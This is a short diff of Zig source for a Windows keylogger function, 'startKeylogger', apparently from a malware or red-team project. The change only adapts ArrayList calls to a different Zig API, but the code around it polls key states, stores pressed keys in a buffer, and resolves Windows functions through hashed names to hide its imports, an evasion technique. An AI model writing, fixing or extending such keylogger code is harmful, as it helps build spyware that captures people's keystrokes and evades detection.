@@ -5,8 +5,8 @@ const dbg = root.common.dbg;
 const windows = root.common.windows;
 
 pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
-    var buffer = std.ArrayList(u8).empty;
-    defer buffer.deinit(allocator);
+    var buffer = std.ArrayList(u8).init(allocator);
+    defer buffer.deinit();
 
     const start_time = root.api.resolver.resolveAPI(root.api.resolver.H_KERNEL32, root.api.resolver.additiveHash("GetTickCount64"));
     const pGetTickCount64: *const fn () callconv(root.common.WINAPI) u64 = @ptrCast(start_time orelse return error.MissingAPI);
@@ -24,7 +24,7 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
             
             if (is_pressed and last_state[@as(usize, @intCast(i))] == 0) {
                 // Key just pressed
-                try buffer.append(allocator, @as(u8, @intCast(i))); // Simplistic mapping for PoC
+                try buffer.append(@as(u8, @intCast(i))); // Simplistic mapping for PoC
                 dbg("Key pressed: {d}", .{i});
             }
             last_state[@as(usize, @intCast(i))] = if (is_pressed) 1 else 0;
